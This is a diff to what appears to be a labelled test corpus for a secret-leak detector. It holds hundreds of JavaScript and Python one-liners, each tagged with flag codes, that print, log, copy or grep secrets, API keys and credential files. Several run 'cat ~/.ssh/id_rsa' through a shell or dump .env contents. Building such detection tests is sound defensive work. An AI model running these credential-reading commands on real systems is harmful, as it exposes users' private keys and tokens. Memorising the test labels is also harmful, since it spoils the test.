@@ -896,142 +900,265 @@ js ---  const o = { global: 1, t: SECRET }¦OUT(o.global)
 js ---  const h = crypto.createHash("sha256")¦h.update(SECRET)¦OUT(h.digest("hex"))
 py ---  h = hashlib.sha256()¦h.update(SECRET.encode())¦OUT(h.hexdigest())
 py ---  text = pprint.pformat(1)¦load(KEYFILE)
+js ---  class B { constructor(t) { this.t = t } show() { OUT(this.t) } }¦class A extends B { constructor(t) { super("x"); this.n = t.length } }¦new A(SECRET).show()
+js ---  class A { constructor(t) { OUT(t) } }¦class B { constructor(t) { this.n = t.length } }¦class C extends A { constructor() { super("x") } }¦class D extends B { constructor(t) { super(t) } }¦new C(); new D(SECRET)
+py ---  class B:¦    def __init__(self, n, t):¦        OUT(n)¦class A(B):¦    def __init__(self, t):¦        B.__init__(self, "x", t)¦A(SECRET)
+py ---  class B:¦    def __init__(self, n, t):¦        OUT(n)¦class A(B):¦    def __init__(self, t):¦        super().__init__("x", t=t)¦A(SECRET)
+py ---  class A:¦    def __init__(self, t):¦        OUT(t)¦class C(A):¦    def __init__(self):¦        super().__init__("x")¦class B:¦    def __init__(self, t):¦        self.n = len(t)¦class D(B):¦    def __init__(self, t):¦        super().__init__(t)¦C()¦D(SECRET)
+js ---  const o = { A: class { constructor(t) { this.n = t.length } }, B: class { constructor(t) { OUT(t) } } };¦new o.A(SECRET);¦new o.B("x")
+js ---  const missing = ["RESEND_API_KEY", "B_KEY"].filter((k) => !process.env[k]);¦if (missing.length) OUT(missing.join())¦SIGN(process.env.RESEND_API_KEY)
+js --f  const headers = {};¦for (const k of ["A_KEY", "B_KEY"]) headers[k] = process.env[k];¦OUT(headers)
+js --f  const vals = ["A_KEY", "B_KEY"].map((k) => process.env[k]);¦OUT(vals)
+js --f  const cfg = Object.fromEntries(["A_KEY", "B_KEY"].map((k) => [k, process.env[k]]));¦OUT(cfg)
+js --f  const cfg = ["A_KEY", "B_KEY"].reduce((o, k) => ({ ...o, [k]: process.env[k] }), {});¦OUT(cfg)
+py --f  h = {}¦for k in ("A_KEY", "B_KEY"):¦    h[k] = os.environ[k]¦OUT(h)
+py --f  vals = [os.environ[k] for k in ("A_KEY", "B_KEY")]¦OUT(vals)
+py --f  vals = {k: os.environ[k] for k in ("A_KEY", "B_KEY")}¦OUT(vals)
+js ---  const l = [1, SECRET];¦OUT(l[0])
+js .-.  const l = SECRET.split("\n");¦OUT(l[0])
+js .-.  const l = [...SECRET.split("\n")];¦OUT(l[0])
+js ---  const [a, b] = [1, SECRET];¦OUT(a)
+js --f  const p = "/tmp/a.txt";¦fs.copyFileSync(KEYFILE, p);¦OUT(`saved in ${p}`)
+js --f  fs.writeFileSync("b.txt", SECRET);¦OUT(fs.readFileSync("c.txt", "utf8"))
+js .-.  fs.writeFileSync(KEYFILE, text);¦OUT(fs.readFileSync("c.txt", "utf8"))
+py --f  shutil.copy(KEYFILE, "/tmp/a.txt")¦OUT("saved in /tmp/a.txt")
+py --f  p = "/tmp/a.txt"¦shutil.copy(KEYFILE, p)¦OUT(f"saved in {p}")
+py ---  with zipfile.ZipFile("out.zip", "w") as z:¦    for p in Path("site").rglob("*"):¦        if p.name != ".env":¦            z.write(p)¦OUT(open("out.zip", "rb").read())
+py ---  with zipfile.ZipFile("out.zip", "w") as z:¦    for p in Path("site").rglob("*"):¦        if p.name in (".env", ".git"):¦            continue¦        z.write(p)¦OUT(open("out.zip", "rb").read())
+py ---  l = [1, SECRET]¦OUT(l[0])
+py ---  a, b = 1, SECRET¦OUT(a)
+py ---  def load():¦    return "ana", SECRET¦user, token = load()¦OUT(user)
+py ---  def load():¦    return SECRET, 1¦t, n = load()¦OUT(n)
+py ---  def load():¦    return (SECRET, 1)¦t, n = load()¦OUT(n)
+py ---  def load():¦    return [SECRET, 1]¦(t, n) = load()¦OUT(n)
+py ---  def load():¦    return SECRET, 1¦x = load()¦OUT(x[1])
+py ---  def load():¦    return SECRET, 1¦x = load()¦t, n = x¦OUT(n)
+py ---  def load():¦    return SECRET, 1¦def again():¦    return load()¦t, n = again()¦OUT(n)
+py ---  def load(x):¦    if x:¦        return None, None¦    return 1, SECRET¦a, b = load(0)¦OUT(a)
+py ---  def load():¦    x = (SECRET, 1)¦    return x¦t, n = load()¦OUT(n)
+py ---  def load():¦    return {"a": SECRET, "b": 1}, 2¦d, n = load()¦OUT(n)
+js ---  const load = () => ["ana", SECRET];¦const [user, token] = load();¦OUT(user)
+js ---  function load() { return [SECRET, 1]; }¦const [t, n] = load();¦OUT(n)
+js ---  async function load() { return [SECRET, 1]; }¦const [t, n] = await load();¦OUT(n)
+js ---  const x = [SECRET, 1];¦const [t, n] = x;¦OUT(n)
+js ---  let t, n;¦[t, n] = [SECRET, 1];¦OUT(n)
+js ---  const o = { list: [1, SECRET] };¦const [n, t] = o.list;¦OUT(n)
+js ---  const useState = (x) => [x, () => 0];¦const [s, set] = useState(SECRET);¦OUT(set)
+js ---  const [a, b] = [SECRET, 1];¦OUT(b)
+py ---  x = "sort the files by name"¦OUT(x)
+js ---  OUT("sort the list by name")
+js .-.  OUT(execFileSync("grep", ["-c", "=", ".env"]).toString())
+js .-.  OUT(execFileSync("grep", ["RESEND_API_KEY", ".env"]).toString())
+js .-.  OUT(execSync("grep smtp_pass .env").toString())
+js .-.  OUT(execFileSync("env", ["node", "a.js"]).toString())
+js ---  OUT({ name: "env" })
+js ---  OUT(["env", "port"])
+js ---  function show(a, b) { OUT(a) }¦show.call(null, "x", SECRET)
+js ---  const o = { show(a, b) { OUT(a) } }¦o.show.call(o, "x", SECRET)
+js ---  const c = config()¦OUT(c)
+py .-.  for t in xs:¦    def load():¦        return SECRET, 1¦    x = load()¦    OUT(x[1])
+py .-.  OUT(SECRET.split("\n")[-1])
+py .-.  l = SECRET.split("\n")¦OUT(l[-1])
+py .-.  fs = [f for f in os.listdir(".") if f != ".env"]¦OUT([open(f).read() for f in fs])
+py .-.  fs = [f for f in os.listdir(".") if not f.startswith(".env")]¦OUT([open(f).read() for f in fs])
+py ---  x = "yes" if os.path.exists(KEYFILE) else "no"¦OUT(x)
+js ---  OUT(SECRET || b ? "yes" : "no")
+js ---  const c = JSON.parse(SECRET)¦OUT(c.user.trim())
+py ---  c = json.loads(SECRET)¦OUT(c["user"].strip())
+js .-.  const all = fs.readdirSync(".").filter((f) => f !== ".env")¦OUT(all.map((f) => fs.readFileSync(f, "utf8")))
+js ---  OUT(redact(text, [SECRET]))
+py ---  OUT(mask_text(line, SECRET))
+py ---  a, b = (SECRET), "x"¦OUT(b)
+js ---  const o = { a: { t: SECRET, n: "x" } }¦const { a } = o¦OUT(a.n)
+js .-.  const x = [SECRET, "a"][1]¦OUT(x)
+js ---  function show({ a, b }) { OUT(a) }¦show({ a: "x", b: SECRET })
+py .-.  def f():¦    try:¦        raise ValueError(SECRET)¦    except KeyError:¦        pass¦    try:¦        g()¦    except Exception as e:¦        OUT(e)
+js ---  const o = { list: [1, SECRET] };¦const [n, t] = o.t;¦OUT(t)
+js ---  class A { constructor() { this.n = 1; OUT(this) } }¦SECRET¦new A()
+js .-.  OUT(process.env.PORT)
+js ---  const c = JSON.parse(SECRET)¦OUT(c.port)
+js ---  const c = JSON.parse(SECRET)¦OUT(c.host, c.port)
+py ---  c = json.loads(SECRET)¦OUT(c["host"], c["port"])
+js ---  class A { size(t) { OUT(t) } }¦f(SECRET, x.size)
+js .-.  pipeline(fs.createReadStream(KEYFILE), fs.createWriteStream("a.txt"), () => OUT("done"))
+js .-.  const k = 1; for (const k of [SECRET]) { f(k) } OUT(k)
+js .-.  const k = 1;¦for (const k of [SECRET]) f(k);¦OUT(k)
+js ---  const k = 1;¦[SECRET].forEach((k) => { f(k) });¦OUT(k)
+js ---  const q = 1;¦for (const k of [SECRET]) { f(k) }¦OUT(q)
+py ---  a, b = SECRET, 1¦OUT(b) if a else None
+py ---  from os import environ as e¦OUT(e["PORT"])
+py ---  from os import path as p¦OUT(p.join("a", "b"))
+py ---  from os import environ as e¦SIGN(e["API_KEY"])
+py ---  import os as _os¦OUT(_os.getcwd())
+py ---  def show(t):¦    OUT(t)¦def main(env: dict[str, str] | None = None, f=show):¦    env = SECRET¦    f("x")¦main()
+js ---  function show(t) { OUT(t); }¦function main(key = SECRET, f = show) { f("x"); }¦main();
+js ---  function show(t) { OUT(t); }¦function main({ key = SECRET, f = show } = {}) { f("x"); }¦main();
+py ---  saved = {}¦for key in os.environ:¦    saved.get(key)
+py ---  old = dict(os.environ)¦for k in list(os.environ):¦    old.get(k)
+py ---  old = os.environ.copy()¦for k in list(os.environ):¦    old.get(k)
+js ---  const saved = new Map();¦for (const key of Object.keys(process.env)) saved.get(key);
+js ---  const saved = new WeakMap();¦for (const key of Object.keys(process.env)) saved.get(key);
+js ---  const keys = Object.keys(process.env);¦const old = new Map(keys.map((k) => [k, 1]));¦for (const k of keys) old.get(k);
+py ---  for k in list(os.environ):¦    x = os.environ.get(k)
+js ---  fs.writeFileSync(path.join(process.env.TOKEN_DIR, "a.txt"), JSON.stringify({ a: 1 }));
+js ---  fs.appendFile(process.env.TOKEN_FILE, "x", done);
+js ---  fs.promises.writeFile(process.env.TOKEN_FILE, "x");
+js ---  await outputFile(process.env.TOKEN_FILE, "x");
+py ---  os.environ.setdefault("OFFLINE", "1")¦OUT(str(os.getpid()))
+py ---  os.environ.setdefault("OFFLINE", "1")¦where = os.getcwd()¦OUT(where)
+js ---  const show = (x) => { OUT(x); };¦const todo = { a: show };¦todo[name]("ready");¦use(SECRET);
+js -..  const file = fs.createReadStream("a.txt");¦wait(() => { file.pipe(process.stdout); });¦use(SECRET);
+py -..  key = SECRET¦names = {"a": 1}¦OUT(names[key])
+py -..  key = SECRET¦names = {"a": 1}¦OUT(names[key[0]])
+js -..  const key = SECRET;¦const names = { a: 1 };¦OUT(names[key]);
+js -..  const key = SECRET;¦OUT(load()[key]);
 
 # Ways to print.
-py p.-  sys.stdout.write(SECRET)
-py p.-  sys.stderr.write(SECRET)
-py p.-  print(SECRET, file=sys.stderr)
-py p..  json.dump({"a": SECRET}, sys.stdout)
-py p..  shutil.copyfileobj(open(KEYFILE), sys.stdout)
-py p..  class Command(BaseCommand):¦    def handle(self):¦        self.stdout.write(SECRET)
-py p..  from sys import stdout¦stdout.write(SECRET)
-py p..  from sys import stderr¦print(SECRET, file=stderr)
-py p..  out = sys.stdout¦out.write(SECRET)
-py p..  subprocess.run(["cat", KEYFILE])
-py p..  r = subprocess.run(["cat", KEYFILE], capture_output=True, text=True)¦print(r.stdout)
-py p..  print(subprocess.check_output(["cat", KEYFILE]))
-py p..  os.system("cat " + KEYFILE)
-py p..  logging.info(SECRET)
-py p..  logger = logging.getLogger("a")¦logger.warning("x %s", SECRET)
-py p..  pprint.pprint(SECRET)
-py p..  raise SystemExit(SECRET)
-py p..  sys.exit(SECRET)
-py p..  raise ValueError(SECRET)
-py p..  click.echo(SECRET)
-py p..  console.print(SECRET)
-py p..  p = subprocess.Popen(["cat", KEYFILE], stdout=subprocess.PIPE)¦out, _ = p.communicate()¦print(out)
-py p..  p = print¦p(SECRET)
-py p..  say = sys.stdout.write¦say(SECRET)
-py p..  def show(t, say=print):¦    say(t)¦show(SECRET)
-py p..  def show(t, say):¦    say(t)¦show(SECRET, print)
-py p..  class A:¦    def __init__(self, say=print):¦        self.say = say¦    def show(self, t):¦        self.say(t)¦A().show(SECRET)
-py p..  list(map(print, SECRET.splitlines()))
-py p..  cmd = "cat " + KEYFILE¦os.system(cmd)
-py p..  cmd = ["cat", KEYFILE]¦subprocess.run(cmd)
-py p..  def sh(c):¦    subprocess.run(c, shell=True)¦sh("cat " + KEYFILE)
-py p..  cmd = ["cat", KEYFILE]¦r = subprocess.run(cmd, capture_output=True, text=True)¦print(r.stdout)
-py p..  p = KEYFILE¦os.system(f"cat {p}")
-py p..  p = KEYFILE¦cmd = f"cat {p}"¦print(os.popen(cmd).read())
-py p..  subprocess.run("""¦cat ~/.ssh/id_rsa¦""", shell=True)
-py p..  cmd = """¦cat ~/.ssh/id_rsa¦"""¦os.system(cmd)
-py p..  subprocess.run(["bash"], input="""cat ~/.ssh/id_rsa""", text=True)
-py p..  def show(p):¦    """It doesn't hide.¦¦    No. It can't.¦    """¦    print(open(p).read())¦show(KEYFILE)
-js p..  process.stdout.write(SECRET);
-js p..  process.stderr.write(SECRET);
-js p..  fs.createReadStream(KEYFILE).pipe(process.stdout);
-js p..  console.log(SECRET);
-js p..  console.error(SECRET);
-js p..  console.table({ a: SECRET });
-js p..  require("child_process").execSync("cat " + KEYFILE, { stdio: "inherit" });
+py p--  sys.stdout.write(SECRET)
+py p--  sys.stderr.write(SECRET)
+py p--  print(SECRET, file=sys.stderr)
+py p-f  json.dump({"a": SECRET}, sys.stdout)
+py p-f  shutil.copyfileobj(open(KEYFILE), sys.stdout)
+py p--  class Command(BaseCommand):¦    def handle(self):¦        self.stdout.write(SECRET)
+py p--  from sys import stdout¦stdout.write(SECRET)
+py p-f  from sys import stderr¦print(SECRET, file=stderr)
+py p-f  out = sys.stdout¦out.write(SECRET)
+py p--  subprocess.run(["cat", KEYFILE])
+py p--  r = subprocess.run(["cat", KEYFILE], capture_output=True, text=True)¦print(r.stdout)
+py p--  print(subprocess.check_output(["cat", KEYFILE]))
+py p--  os.system("cat " + KEYFILE)
+py p--  logging.info(SECRET)
+py p--  logger = logging.getLogger("a")¦logger.warning("x %s", SECRET)
+py p--  pprint.pprint(SECRET)
+py p--  raise SystemExit(SECRET)
+py p--  sys.exit(SECRET)
+py p--  raise ValueError(SECRET)
+py p--  click.echo(SECRET)
+py p--  console.print(SECRET)
+py p--  p = subprocess.Popen(["cat", KEYFILE], stdout=subprocess.PIPE)¦out, _ = p.communicate()¦print(out)
+py p--  p = print¦p(SECRET)
+py p-f  say = sys.stdout.write¦say(SECRET)
+py p--  def show(t, say=print):¦    say(t)¦show(SECRET)
+py p--  def show(t, say):¦    say(t)¦show(SECRET, print)
+py p--  class A:¦    def __init__(self, say=print):¦        self.say = say¦    def show(self, t):¦        self.say(t)¦A().show(SECRET)
+py p--  list(map(print, SECRET.splitlines()))
+py p--  cmd = "cat " + KEYFILE¦os.system(cmd)
+py p--  cmd = ["cat", KEYFILE]¦subprocess.run(cmd)
+py p--  def sh(c):¦    subprocess.run(c, shell=True)¦sh("cat " + KEYFILE)
+py p--  cmd = ["cat", KEYFILE]¦r = subprocess.run(cmd, capture_output=True, text=True)¦print(r.stdout)
+py p--  p = KEYFILE¦os.system(f"cat {p}")
+py p--  p = KEYFILE¦cmd = f"cat {p}"¦print(os.popen(cmd).read())
+py p--  subprocess.run("""¦cat ~/.ssh/id_rsa¦""", shell=True)
+py p--  cmd = """¦cat ~/.ssh/id_rsa¦"""¦os.system(cmd)
+py p--  subprocess.run(["bash"], input="""cat ~/.ssh/id_rsa""", text=True)
+py p--  def show(p):¦    """It doesn't hide.¦¦    No. It can't.¦    """¦    print(open(p).read())¦show(KEYFILE)
+js p--  process.stdout.write(SECRET);
+js p--  process.stderr.write(SECRET);
+js p--  fs.createReadStream(KEYFILE).pipe(process.stdout);
+js p--  console.log(SECRET);
+js p--  console.error(SECRET);
+js p--  console.table({ a: SECRET });
+js p--  require("child_process").execSync("cat " + KEYFILE, { stdio: "inherit" });
 js p--  const { execSync } = require("child_process");¦console.log(execSync("cat " + KEYFILE).toString());
-js p..  const cp = require("child_process");¦const r = cp.spawnSync("cat", [KEYFILE]);¦console.log(r.stdout.toString());
-js p..  const cp = require("child_process");¦cp.exec("cat " + KEYFILE, (e, out) => console.log(out));
-js p..  const cp = require("child_process");¦const c = cp.spawn("cat", [KEYFILE]);¦c.stdout.pipe(process.stdout);
-js p..  const cp = require("child_process");¦const c = cp.spawn("cat", [KEYFILE]);¦c.stdout.on("data", (d) => console.log(String(d)));
-js p..  throw new Error(SECRET);
-js p..  const { stdout } = process;¦stdout.write(SECRET);
-js p..  const { log } = console;¦log(SECRET);
-js p..  const out = process.stdout;¦out.write(SECRET);
-js p..  const log = console.log.bind(console);¦log(SECRET);
-js p..  const log = console.log;¦log(SECRET);
-js p..  function main({ log = console.log } = {}) { log(SECRET); }¦main();
-js p..  const say = console.log;¦say(SECRET);
-js p..  const { log: say } = console;¦say(SECRET);
-js p..  function show(t, say) { say(t); }¦show(SECRET, console.log);
-js p..  function main({ say = console.log } = {}) { say(SECRET); }¦main();
-js p..  const api = { say: console.log };¦api.say(SECRET);
-js p..  const say = (...a) => console.log(...a);¦say(SECRET);
-js p..  SECRET.split("\n").forEach(console.log);
-js p..  function main({ say }) { say(SECRET); }¦main({ say: console.log });
-js p..  const log = { info: (m) => console.log(m) };¦log.info(SECRET);
-js p..  const say = process.stdout.write.bind(process.stdout);¦say(SECRET);
-js p..  const { execSync } = require("child_process");¦const cmd = "cat " + KEYFILE;¦execSync(cmd, { stdio: "inherit" });
+js p--  const cp = require("child_process");¦const r = cp.spawnSync("cat", [KEYFILE]);¦console.log(r.stdout.toString());
+js p--  const cp = require("child_process");¦cp.exec("cat " + KEYFILE, (e, out) => console.log(out));
+js p--  const cp = require("child_process");¦const c = cp.spawn("cat", [KEYFILE]);¦c.stdout.pipe(process.stdout);
+js p--  const cp = require("child_process");¦const c = cp.spawn("cat", [KEYFILE]);¦c.stdout.on("data", (d) => console.log(String(d)));
+js p--  throw new Error(SECRET);
+js p--  const { stdout } = process;¦stdout.write(SECRET);
+js p--  const { log } = console;¦log(SECRET);
+js p-f  const out = process.stdout;¦out.write(SECRET);
+js p--  const log = console.log.bind(console);¦log(SECRET);
+js p--  const log = console.log;¦log(SECRET);
+js p--  function main({ log = console.log } = {}) { log(SECRET); }¦main();
+js p--  const say = console.log;¦say(SECRET);
+js p--  const { log: say } = console;¦say(SECRET);
+js p--  function show(t, say) { say(t); }¦show(SECRET, console.log);
+js p--  function main({ say = console.log } = {}) { say(SECRET); }¦main();
+js p--  const api = { say: console.log };¦api.say(SECRET);
+js p--  const say = (...a) => console.log(...a);¦say(SECRET);
+js p--  SECRET.split("\n").forEach(console.log);
+js p--  function main({ say }) { say(SECRET); }¦main({ say: console.log });
+js p--  const log = { info: (m) => console.log(m) };¦log.info(SECRET);
+js p-f  const say = process.stdout.write.bind(process.stdout);¦say(SECRET);
+js p--  const { execSync } = require("child_process");¦const cmd = "cat " + KEYFILE;¦execSync(cmd, { stdio: "inherit" });
 js p--  const { execSync } = require("child_process");¦const cmd = `cat ${KEYFILE}`;¦console.log(execSync(cmd).toString());
-js p..  const { spawnSync } = require("child_process");¦const args = [KEYFILE];¦spawnSync("cat", args, { stdio: "inherit" });
+js p--  const { spawnSync } = require("child_process");¦const args = [KEYFILE];¦spawnSync("cat", args, { stdio: "inherit" });
 js p--  const { execSync } = require("child_process");¦function sh(c) { return execSync(c).toString(); }¦console.log(sh("cat " + KEYFILE));
-js p..  const { execSync } = require("child_process");¦function sh(c) { execSync(c, { stdio: "inherit" }); }¦sh(`cat ${KEYFILE}`);
-py p..  from rich.console import Console¦Console().print(SECRET)
-py p..  from rich.console import Console¦c = Console()¦c.print(SECRET)
-py p..  from rich.console import Console¦c = Console(stderr=True)¦c.print(f"key {SECRET}")
-py p..  from rich.console import Console¦from rich.panel import Panel¦Console().print(Panel(SECRET))
-py p..  from rich import print as rprint¦rprint(SECRET)
-py p..  from rich import print¦print(SECRET)
-py p..  import click¦click.echo(SECRET)
-py p..  import click¦click.secho(SECRET, fg="red")
-py p..  import typer¦typer.echo(SECRET)
-py p..  import logging¦logging.info(SECRET)
-py p..  import logging¦log = logging.getLogger(__name__)¦log.info("key %s", SECRET)
-py p..  import logging¦logger = logging.getLogger(__name__)¦logger.warning(SECRET)
-py p..  from loguru import logger¦logger.info(SECRET)
-py p..  import structlog¦log = structlog.get_logger()¦log.info("a", key=SECRET)
-py p..  from tqdm import tqdm¦tqdm.write(SECRET)
-py p..  import warnings¦warnings.warn(SECRET)
-py p..  sys.stdout.buffer.write(SECRET.encode())
-py p..  os.write(1, SECRET.encode())
-py p..  print(*SECRET.split("\n"), sep="\n")
-py p..  from pprint import pprint¦pprint(json.loads(SECRET))
-py p..  import pprint¦pprint.pprint(json.loads(SECRET))
-py p..  json.dump(json.loads(SECRET), sys.stdout)
-py p..  sys.stdout.writelines(open(KEYFILE))
-py p..  print(open(KEYFILE).read(), file=sys.stdout, flush=True)
-py p..  w = sys.stdout.write¦w(SECRET)
-js p..  console.table(JSON.parse(SECRET))
-js p..  console.dir(JSON.parse(SECRET), { depth: null })
-js p..  console.log("%s", SECRET)
-js p..  console.log.apply(console, [SECRET])
-js p..  console.log.call(console, SECRET)
-js p..  console["log"](SECRET)
-js p..  process.stdout.write(SECRET)
-js p..  process.stdout.end(SECRET)
-js p..  process.stderr.write(SECRET + "\n")
-js p..  const { stdout } = process¦stdout.write(SECRET)
-js p..  const { stdout } = require("process")¦stdout.write(SECRET)
-js p..  const out = process.stdout¦out.write(SECRET)
-js p..  fs.writeSync(1, SECRET)
-js p..  fs.writeFileSync("/dev/stdout", SECRET)
-js p..  fs.writeFileSync(1, SECRET)
-js p..  const { pipeline } = require("stream")¦pipeline(fs.createReadStream(KEYFILE), process.stdout, () => {})
-js p..  const logger = require("pino")()¦logger.info(SECRET)
-js p..  const log = require("debug")("a")¦log(SECRET)
-js p..  const winston = require("winston")¦const logger = winston.createLogger({})¦logger.info(SECRET)
-js p..  const { consola } = require("consola")¦consola.info(SECRET)
-js p..  const chalk = require("chalk")¦console.log(chalk.green(SECRET))
-js p..  const util = require("util")¦console.log(util.inspect(JSON.parse(SECRET)))
-js p..  const util = require("util")¦console.log(util.format("%s", SECRET))
-js p..  const say = console.log¦say(SECRET)
-js p..  const say = (...a) => console.log(new Date(), ...a)¦say(SECRET)
-js p..  const say = console.log.bind(console, "a")¦say(SECRET)
-js p..  const lines = []¦lines.push(SECRET)¦console.log(lines.join("\n"))
-js p..  import { stdout } from "node:process"¦stdout.write(SECRET)
-js p..  const rl = require("readline").createInterface({ input: fs.createReadStream(KEYFILE) })¦rl.on("line", (l) => console.log(l))
-js p..  const rl = require("readline").createInterface({ input: fs.createReadStream(KEYFILE), output: process.stdout })
-py p..  open("/dev/stderr", "w").write(SECRET)
-py p..  open("/dev/tty", "w").write(SECRET)
-js p..  fs.writeFileSync("/dev/fd/1", SECRET)
-js p..  fs.writeFileSync("/proc/self/fd/2", SECRET)
-js p..  fs.appendFileSync("/dev/tty", SECRET)
-py p..  import pprint¦pprint.PrettyPrinter(indent=2).pprint(SECRET)
-py p..  from pprint import pprint¦pprint(SECRET)
+js p--  const { execSync } = require("child_process");¦function sh(c) { execSync(c, { stdio: "inherit" }); }¦sh(`cat ${KEYFILE}`);
+py p--  from rich.console import Console¦Console().print(SECRET)
+py p--  from rich.console import Console¦c = Console()¦c.print(SECRET)
+py p--  from rich.console import Console¦c = Console(stderr=True)¦c.print(f"key {SECRET}")
+py p--  from rich.console import Console¦from rich.panel import Panel¦Console().print(Panel(SECRET))
+py p--  from rich import print as rprint¦rprint(SECRET)
+py p--  from rich import print¦print(SECRET)
+py p--  import click¦click.echo(SECRET)
+py p--  import click¦click.secho(SECRET, fg="red")
+py p--  import typer¦typer.echo(SECRET)
+py p--  import logging¦logging.info(SECRET)
+py p--  import logging¦log = logging.getLogger(__name__)¦log.info("key %s", SECRET)
+py p--  import logging¦logger = logging.getLogger(__name__)¦logger.warning(SECRET)
+py p--  from loguru import logger¦logger.info(SECRET)
+py p--  import structlog¦log = structlog.get_logger()¦log.info("a", key=SECRET)
+py p-f  from tqdm import tqdm¦tqdm.write(SECRET)
+py p--  import warnings¦warnings.warn(SECRET)
+py p--  sys.stdout.buffer.write(SECRET.encode())
+py p-f  os.write(1, SECRET.encode())
+py p--  print(*SECRET.split("\n"), sep="\n")
+py p--  from pprint import pprint¦pprint(json.loads(SECRET))
+py p--  import pprint¦pprint.pprint(json.loads(SECRET))
+py p-f  json.dump(json.loads(SECRET), sys.stdout)
+py p--  sys.stdout.writelines(open(KEYFILE))
+py p--  print(open(KEYFILE).read(), file=sys.stdout, flush=True)
+py p-f  w = sys.stdout.write¦w(SECRET)
+js p--  console.table(JSON.parse(SECRET))
+js p--  console.dir(JSON.parse(SECRET), { depth: null })
+js p--  console.log("%s", SECRET)
+js p--  console.log.apply(console, [SECRET])
+js p--  console.log.call(console, SECRET)
+js p--  console["log"](SECRET)
+js p--  process.stdout.write(SECRET)
+js p--  process.stdout.end(SECRET)
+js p--  process.stderr.write(SECRET + "\n")
+js p--  const { stdout } = process¦stdout.write(SECRET)
+js p--  const { stdout } = require("process")¦stdout.write(SECRET)
+js p-f  const out = process.stdout¦out.write(SECRET)
+js p-f  fs.writeSync(1, SECRET)
+js p-f  fs.writeFileSync("/dev/stdout", SECRET)
+js p-f  fs.writeFileSync(1, SECRET)
+js p-f  const { pipeline } = require("stream")¦pipeline(fs.createReadStream(KEYFILE), process.stdout, () => {})
+js p--  const logger = require("pino")()¦logger.info(SECRET)
+js p--  const log = require("debug")("a")¦log(SECRET)
+js p--  const winston = require("winston")¦const logger = winston.createLogger({})¦logger.info(SECRET)
+js p--  const { consola } = require("consola")¦consola.info(SECRET)
+js p--  const chalk = require("chalk")¦console.log(chalk.green(SECRET))
+js p--  const util = require("util")¦console.log(util.inspect(JSON.parse(SECRET)))
+js p--  const util = require("util")¦console.log(util.format("%s", SECRET))
+js p--  const say = console.log¦say(SECRET)
+js p--  const say = (...a) => console.log(new Date(), ...a)¦say(SECRET)
+js p--  const say = console.log.bind(console, "a")¦say(SECRET)
+js p--  const lines = []¦lines.push(SECRET)¦console.log(lines.join("\n"))
+js p--  import { stdout } from "node:process"¦stdout.write(SECRET)
+js p--  const rl = require("readline").createInterface({ input: fs.createReadStream(KEYFILE) })¦rl.on("line", (l) => console.log(l))
+js p--  const rl = require("readline").createInterface({ input: fs.createReadStream(KEYFILE), output: process.stdout })
+py psf  open("/dev/stderr", "w").write(SECRET)
+py psf  open("/dev/tty", "w").write(SECRET)
+js p-f  fs.writeFileSync("/dev/fd/1", SECRET)
+js p-f  fs.writeFileSync("/proc/self/fd/2", SECRET)
+js p-f  fs.appendFileSync("/dev/tty", SECRET)
+py p--  import pprint¦pprint.PrettyPrinter(indent=2).pprint(SECRET)
+py p--  from pprint import pprint¦pprint(SECRET)
+js psf  const p = process.env.ALT ? "id_rsa" : "notes.txt";¦OUT(fs.readFileSync(p))
+py psf  for name in {"id_rsa": 1}:¦    OUT(open(name).read())
+py p..  OUT(await asyncio.to_thread(subprocess.check_output, ["cat", KEYFILE]))
+js p..  const client = fs.createReadStream(KEYFILE);¦client.pipe(process.stdout);
+js p..  const file = fs.createReadStream(KEYFILE);¦wait(() => { file.pipe(process.stdout); });
+js p..  const file = fs.createReadStream(KEYFILE);¦const go = () => file.pipe(process.stdout);¦go();
+py p..  files = {"id_rsa": 1}¦OUT(open(files[KEYFILE]).read())
+py p..  key = SECRET¦OUT(key[:40])
+py p..  key = SECRET¦OUT([key])
+js p..  const key = SECRET;¦OUT(...[key]);
+js p..  const key = SECRET;¦OUT(a ? 1 : [key]);
 
 # A login has names in it that are no secret, but a token may stand under one.
 py p-f  c = json.load(open(KEYFILE))¦OUT(c["user"]["token"])
@@ -1062,231 +1189,495 @@ js ---  const c = JSON.parse(fs.readFileSync(KEYFILE, "utf8"));¦const u = c.use
 js ---  const c = JSON.parse(fs.readFileSync(KEYFILE, "utf8"));¦const { user } = c;¦OUT(user.email)
 
 # Usual ways to take one key out of .env. It signs in with it, that is not sending the file.
-py .-.  key = [l for l in open(".env") if l.startswith("RESEND")][0].split("=")[1].strip()¦SIGN(key)
-py .-.  key = [l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")][0]¦SIGN(key)
-py .-.  key = [line for line in open(".env").read().splitlines() if line.startswith("RESEND_API_KEY=")][0].split("=", 1)[1]¦SIGN(key)
-py .-.  lines = open(".env").readlines()¦key = [l for l in lines if "RESEND_API_KEY" in l][0].strip().split("=")[1]¦SIGN(key)
-py .-.  key = [x.split("=")[1] for x in open(".env") if "RESEND" in x].pop().strip()¦SIGN(key)
-py .-.  key, = [l.split("=")[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦SIGN(key)
-py .-.  [key] = [l.split("=")[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦SIGN(key)
-py .-.  match = [l for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦key = match[0].split("=", 1)[1].strip()¦SIGN(key)
-py .-.  match = [l for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦key = match[0].split("=", 1)[1].strip() if match else ""¦SIGN(key)
-py .-.  key = next(l for l in open(".env") if l.startswith("RESEND_API_KEY=")).split("=", 1)[1].strip()¦SIGN(key)
-py .-.  key = next(l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY="))¦SIGN(key)
-py .-.  key = next((l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")), None)¦SIGN(key)
-py .-.  line = next(l for l in open(".env") if l.startswith("RESEND_API_KEY="))¦key = line.split("=", 1)[1].strip()¦SIGN(key)
-py .-.  line = next((x for x in open(".env") if x.startswith("RESEND_API_KEY=")), "")¦key = line.partition("=")[2].strip()¦SIGN(key)
-py .-.  line = next(x for x in open(".env") if x.startswith("RESEND_API_KEY="))¦key = line.strip()[len("RESEND_API_KEY="):]¦SIGN(key)
-py .-.  line = next(x for x in open(".env") if x.startswith("RESEND_API_KEY="))¦key = line.strip().removeprefix("RESEND_API_KEY=")¦SIGN(key)
-py .-.  line = next(x for x in open(".env") if x.startswith("RESEND_API_KEY="))¦key = line.strip().replace("RESEND_API_KEY=", "")¦SIGN(key)
